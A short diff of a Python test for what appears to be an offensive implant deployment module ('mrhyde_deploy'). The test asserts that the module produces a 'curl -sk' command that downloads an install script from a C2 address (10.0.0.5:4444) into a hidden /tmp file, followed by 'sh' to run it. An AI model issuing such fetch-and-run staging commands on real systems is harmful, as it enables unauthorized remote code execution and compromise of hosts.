@@ -75,9 +75,7 @@ def test_install_commands_stage_script_and_return_fetch_run(sessions_with_binary
     payload = {"lhost": "10.0.0.5", "c2_port": "4444", "beacon_http_transport": False}
     commands = mrhyde_deploy.install_commands(sessions_with_binary, payload=payload, log_fn=lambda _line: None)
     assert len(commands) == 2
-    assert commands[0] == (
-        "curl -sk https://10.0.0.5:4444/s/mrhyde_install.sh -o /tmp/.mrhyde_install.sh"
-    )
+    assert commands[0] == ("curl -sk https://10.0.0.5:4444/s/mrhyde_install.sh -o /tmp/.mrhyde_install.sh")
     assert commands[1] == "sh /tmp/.mrhyde_install.sh"
     script = (sessions_with_binary / "mrhyde_install.sh").read_text()
     assert "B=https://10.0.0.5:4444/s;" in script
